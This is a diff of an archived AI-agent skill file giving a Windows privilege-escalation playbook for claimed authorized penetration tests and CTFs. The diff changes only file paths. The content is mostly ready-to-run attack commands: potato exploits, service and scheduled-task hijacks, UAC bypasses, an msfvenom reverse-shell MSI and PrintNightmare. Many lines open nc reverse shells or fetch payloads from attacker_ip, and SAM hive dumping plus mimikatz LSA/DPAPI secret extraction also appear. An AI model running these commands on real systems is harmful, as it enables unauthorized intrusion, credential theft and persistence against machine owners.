@@ -1,11 +1,11 @@
-<!-- archived from <DSH_HOME>/skills/security/offensive-windows-privesc/SKILL.md on 2026-10-21 -->
+<!-- archived from /root/.hermes/skills/security/offensive-windows-privesc/SKILL.md on 2026-10-21 -->
 
 ---
 name: offensive-windows-privesc
 description: "Comprehensive Windows privilege escalation methodology for offensive security engagements. Covers the full attack surface from a standard user shell to NT AUTHORITY\\SYSTEM: token impersonation via SeImpersonate and SeAssignPrimaryToken privileges using JuicyPotato, PrintSpoofer, GodPotato, SweetPotato, and RoguePotato; service misconfigurations including unquoted service paths, weak service DACLs, writable service binaries, and insecure service creation permissions; AlwaysInstallElevated MSI exploitation; DLL hijacking through search order abuse, phantom DLL loading, and writable PATH directory injection; UAC bypass techniques via fodhelper.exe, eventvwr.exe, CMSTP, and environment variable manipulation; scheduled task abuse for writable task actions and new task creation; registry autorun exploitation for persistence and escalation; PrintNightmare (CVE-2021-34527) for remote and local privilege escalation; and credential harvesting from SAM database extraction, DPAPI blob decryption, LSA secret dumping, and Credential Manager enumeration. Integrates automated enumeration with WinPEAS, PowerUp, SharpUp, Seatbelt, and BeRoot. Each technique includes detection signatures and defender-side visibility for purple team operations. Maps to MITRE ATT&CK T1548 (Abuse Elevation Control Mechanism) and T1574 (Hijack Execution Flow). Designed for authorized penetration testing, red team engagements, and CTF competitions where you hold a standard user shell and need to escalate to SYSTEM or local Administrator."
 ---
 
-> 归档卡：原目录 `<DSH_HOME>/skills/security/offensive-windows-privesc`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('<DSH_HOME>/skills/security/offensive-windows-privesc/…')`，不要相对 `references/legacy/` 解析。
+> 归档卡：原目录 `/root/.hermes/skills/security/offensive-windows-privesc`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/offensive-windows-privesc/…')`，不要相对 `references/legacy/` 解析。
 
 # Windows Privilege Escalation
 
@@ -33,16 +33,16 @@ Run automated tools first to build a comprehensive picture of the attack surface
 
 ```powershell
 # WinPEAS
-.\winPEASx64.exe > C:\Users\<USER>\winpeas.txt 2>&1
+.\winPEASx64.exe > C:\Users\Public\winpeas.txt 2>&1
 .\winPEASx64.exe servicesinfo  # Specific checks only
 
 # PowerUp
 Import-Module .\PowerUp.ps1
-Invoke-AllChecks | Out-File -FilePath C:\Users\<USER>\powerup.txt
+Invoke-AllChecks | Out-File -FilePath C:\Users\Public\powerup.txt
 
 # SharpUp / Seatbelt / BeRoot
 .\SharpUp.exe audit
-.\Seatbelt.exe -group=all > C:\Users\<USER>\seatbelt.txt
+.\Seatbelt.exe -group=all > C:\Users\Public\seatbelt.txt
 .\beRoot.exe
 ```
 
@@ -67,7 +67,7 @@ whoami /priv
 
 ```powershell
 # JuicyPotato abuses COM DCOM authentication to negotiate a SYSTEM token
-.\JuicyPotato.exe -l 1337 -p C:\Windows\System32\cmd.exe -a "/c C:\Users\<USER>\nc.exe attacker_ip 4444 -e cmd.exe" -t * -c {4991d34b-80a1-4291-83b6-3328366b9097}
+.\JuicyPotato.exe -l 1337 -p C:\Windows\System32\cmd.exe -a "/c C:\Users\Public\nc.exe attacker_ip 4444 -e cmd.exe" -t * -c {4991d34b-80a1-4291-83b6-3328366b9097}
 
 # Common CLSIDs vary by OS version
 # Windows 10: {4991d34b-80a1-4291-83b6-3328366b9097}
@@ -84,14 +84,14 @@ whoami /priv
 .\PrintSpoofer64.exe -i -c powershell.exe
 
 # Direct command execution
-.\PrintSpoofer64.exe -c "C:\Users\<USER>\nc.exe attacker_ip 4444 -e cmd.exe"
+.\PrintSpoofer64.exe -c "C:\Users\Public\nc.exe attacker_ip 4444 -e cmd.exe"
 ```
 
 ### GodPotato (Windows 8-11, Server 2012-2022)
 
 ```powershell
 # Works across a wide range of Windows versions -- choose the right .NET binary
-.\GodPotato-NET4.exe -cmd "C:\Users\<USER>\nc.exe attacker_ip 4444 -e cmd.exe"
+.\GodPotato-NET4.exe -cmd "C:\Users\Public\nc.exe attacker_ip 4444 -e cmd.exe"
 ```
 
 ### SweetPotato and RoguePotato
@@ -102,7 +102,7 @@ whoami /priv
 
 # RoguePotato (Win10 1809+, Server 2019) -- requires attacker relay on port 135
 # Attacker: socat tcp-listen:135,reuseaddr,fork tcp:target_ip:9999
-.\RoguePotato.exe -r attacker_ip -e "C:\Users\<USER>\nc.exe attacker_ip 4444 -e cmd.exe" -l 9999
+.\RoguePotato.exe -r attacker_ip -e "C:\Users\Public\nc.exe attacker_ip 4444 -e cmd.exe" -l 9999
 ```
 
 Choose your potato based on the target OS version. PrintSpoofer and GodPotato have the broadest coverage on modern systems.
@@ -146,7 +146,7 @@ sc start "ServiceName"
 .\accesschk64.exe -uwcqv "Everyone" * /accepteula
 
 # If SERVICE_CHANGE_CONFIG is granted
-sc config "VulnService" binpath= "C:\Users\<USER>\nc.exe attacker_ip 4444 -e cmd.exe"
+sc config "VulnService" binpath= "C:\Users\Public\nc.exe attacker_ip 4444 -e cmd.exe"
 sc stop "VulnService"
 sc start "VulnService"
 
@@ -165,7 +165,7 @@ Invoke-ServiceAbuse -Name 'VulnService' -UserName 'hacker' -Password 'Password12
 # Check if the service binary is writable, then replace it
 icacls "C:\Program Files\Service\binary.exe"
 move "C:\Program Files\Service\binary.exe" "C:\Program Files\Service\binary.exe.bak"
-copy C:\Users\<USER>\payload.exe "C:\Program Files\Service\binary.exe"
+copy C:\Users\Public\payload.exe "C:\Program Files\Service\binary.exe"
 sc stop "ServiceName" && sc start "ServiceName"
 
 # Using PowerUp
@@ -188,7 +188,7 @@ reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallEle
 msfvenom -p windows/x64/shell_reverse_tcp LHOST=attacker_ip LPORT=4444 -f msi -o escalate.msi
 
 # Install with elevated privileges
-msiexec /quiet /qn /i C:\Users\<USER>\escalate.msi
+msiexec /quiet /qn /i C:\Users\Public\escalate.msi
 
 # Using PowerUp
 Write-UserAddMSI
@@ -281,7 +281,7 @@ reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v Cons
 # Set the registry key to execute our command
 New-Item "HKCU:\Software\Classes\ms-settings\Shell\Open\command" -Force
 New-ItemProperty -Path "HKCU:\Software\Classes\ms-settings\Shell\Open\command" -Name "DelegateExecute" -Value "" -Force
-Set-ItemProperty -Path "HKCU:\Software\Classes\ms-settings\Shell\Open\command" -Name "(default)" -Value "cmd /c start C:\Users\<USER>\nc.exe attacker_ip 4444 -e cmd.exe" -Force
+Set-ItemProperty -Path "HKCU:\Software\Classes\ms-settings\Shell\Open\command" -Name "(default)" -Value "cmd /c start C:\Users\Public\nc.exe attacker_ip 4444 -e cmd.exe" -Force
 
 # Trigger fodhelper
 Start-Process "C:\Windows\System32\fodhelper.exe" -WindowStyle Hidden
@@ -297,7 +297,7 @@ Remove-Item "HKCU:\Software\Classes\ms-settings\" -Recurse -Force
 # Works on Windows 7-10
 
 New-Item "HKCU:\Software\Classes\mscfile\Shell\Open\command" -Force
-Set-ItemProperty -Path "HKCU:\Software\Classes\mscfile\Shell\Open\command" -Name "(default)" -Value "cmd /c start C:\Users\<USER>\payload.exe" -Force
+Set-ItemProperty -Path "HKCU:\Software\Classes\mscfile\Shell\Open\command" -Name "(default)" -Value "cmd /c start C:\Users\Public\payload.exe" -Force
 
 # Trigger eventvwr
 Start-Process "C:\Windows\System32\eventvwr.exe"
@@ -319,10 +319,10 @@ UnRegisterOCXs=UnRegisterOCXSection
 [UnRegisterOCXSection]
 %11%\scrobj.dll,NI,http://attacker_ip/payload.sct
 "@
-$inf | Out-File C:\Users\<USER>\bypass.inf
+$inf | Out-File C:\Users\Public\bypass.inf
 
 # Execute CMSTP with the crafted INF
-cmstp.exe /ni /s C:\Users\<USER>\bypass.inf
+cmstp.exe /ni /s C:\Users\Public\bypass.inf
 ```
 
 ---
@@ -333,7 +333,7 @@ Scheduled tasks running as SYSTEM with writable actions or misconfigured permiss
 
 ```powershell
 # Enumerate scheduled tasks
-schtasks /query /fo LIST /v > C:\Users\<USER>\tasks.txt
+schtasks /query /fo LIST /v > C:\Users\Public\tasks.txt
 
 # Find tasks running as SYSTEM
 schtasks /query /fo LIST /v | findstr /i "SYSTEM" -B 5
@@ -342,16 +342,16 @@ schtasks /query /fo LIST /v | findstr /i "SYSTEM" -B 5
 icacls "C:\Path\To\Task\Binary.exe"
 
 # If the binary is writable
-copy C:\Users\<USER>\payload.exe "C:\Path\To\Task\Binary.exe"
+copy C:\Users\Public\payload.exe "C:\Path\To\Task\Binary.exe"
 
 # Check task file permissions (XML definitions)
 .\accesschk64.exe -uwq "C:\Windows\System32\Tasks" /accepteula
 
 # Create a new scheduled task (requires appropriate permissions)
-schtasks /create /tn "Escalate" /tr "C:\Users\<USER>\payload.exe" /sc onstart /ru SYSTEM
+schtasks /create /tn "Escalate" /tr "C:\Users\Public\payload.exe" /sc onstart /ru SYSTEM
 
 # Using PowerShell
-$action = New-ScheduledTaskAction -Execute "C:\Users\<USER>\nc.exe" -Argument "attacker_ip 4444 -e cmd.exe"
+$action = New-ScheduledTaskAction -Execute "C:\Users\Public\nc.exe" -Argument "attacker_ip 4444 -e cmd.exe"
 $trigger = New-ScheduledTaskTrigger -AtStartup
 $principal = New-ScheduledTaskPrincipal -UserId "SYSTEM" -RunLevel Highest
 Register-ScheduledTask -TaskName "Escalate" -Action $action -Trigger $trigger -Principal $principal
@@ -376,7 +376,7 @@ reg query HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce
 
 # If an autorun binary is writable
 move "C:\Program Files\Autorun\app.exe" "C:\Program Files\Autorun\app.exe.bak"
-copy C:\Users\<USER>\payload.exe "C:\Program Files\Autorun\app.exe"
+copy C:\Users\Public\payload.exe "C:\Program Files\Autorun\app.exe"
 
 # Wait for admin login or system reboot
 
@@ -402,10 +402,10 @@ Get-HotFix | Where-Object { $_.HotFixID -match "KB500(05010|05022|05040)" }
 
 # Using the PowerShell PoC
 Import-Module .\CVE-2021-34527.ps1
-Invoke-Nightmare -DLL "C:\Users\<USER>\malicious.dll"
+Invoke-Nightmare -DLL "C:\Users\Public\malicious.dll"
 
 # Using SharpPrintNightmare
-.\SharpPrintNightmare.exe "C:\Users\<USER>\malicious.dll"
+.\SharpPrintNightmare.exe "C:\Users\Public\malicious.dll"
 
 # The DLL executes as SYSTEM when the Spooler processes the driver
 # Common payload: add user to local admins
@@ -435,9 +435,9 @@ Credentials stored on the system can enable lateral movement or direct escalatio
 
 ```powershell
 # SAM and SYSTEM hive extraction (requires admin or backup operators group)
-reg save HKLM\SAM C:\Users\<USER>\SAM
-reg save HKLM\SYSTEM C:\Users\<USER>\SYSTEM
-reg save HKLM\SECURITY C:\Users\<USER>\SECURITY
+reg save HKLM\SAM C:\Users\Public\SAM
+reg save HKLM\SYSTEM C:\Users\Public\SYSTEM
+reg save HKLM\SECURITY C:\Users\Public\SECURITY
 
 # Transfer to attacker machine and extract with secretsdump
 impacket-secretsdump -sam SAM -system SYSTEM -security SECURITY LOCAL
@@ -445,19 +445,19 @@ impacket-secretsdump -sam SAM -system SYSTEM -security SECURITY LOCAL
 # Volume Shadow Copy method (if reg save fails)
 wmic shadowcopy call create Volume='C:\'
 vssadmin list shadows
-copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SAM C:\Users\<USER>\SAM
-copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SYSTEM C:\Users\<USER>\SYSTEM
+copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SAM C:\Users\Public\SAM
+copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SYSTEM C:\Users\Public\SYSTEM
 ```
 
 ### DPAPI and LSA Secrets
 
 ```powershell
 # DPAPI -- list credential blobs
-dir C:\Users\<USER>\AppData\Roaming\Microsoft\Credentials\
-dir C:\Users\<USER>\AppData\Local\Microsoft\Credentials\
+dir C:\Users\<user>\AppData\Roaming\Microsoft\Credentials\
+dir C:\Users\<user>\AppData\Local\Microsoft\Credentials\
 
 # Mimikatz DPAPI decryption (requires SYSTEM or user context)
-mimikatz.exe "privilege::debug" "dpapi::cred /in:C:\Users\<USER>\AppData\Roaming\Microsoft\Credentials\<blob>" exit
+mimikatz.exe "privilege::debug" "dpapi::cred /in:C:\Users\<user>\AppData\Roaming\Microsoft\Credentials\<blob>" exit
 
 # SharpDPAPI for targeted extraction
 .\SharpDPAPI.exe triage
@@ -473,7 +473,7 @@ mimikatz.exe "privilege::debug" "lsadump::secrets" exit
 cmdkey /list
 
 # If credentials are stored for admin accounts, use runas
-runas /savecred /user:DOMAIN\admin "cmd.exe /c whoami > C:\Users\<USER>\whoami.txt"
+runas /savecred /user:DOMAIN\admin "cmd.exe /c whoami > C:\Users\Public\whoami.txt"
 ```
 
 ### Additional Credential Sources
@@ -490,7 +490,7 @@ netsh wlan show profiles
 netsh wlan show profile name="NetworkName" key=clear
 
 # PowerShell history
-type C:\Users\<USER>\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
+type C:\Users\<user>\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt
 
 # Saved RDP connections
 reg query "HKCU\Software\Microsoft\Terminal Server Client\Servers"
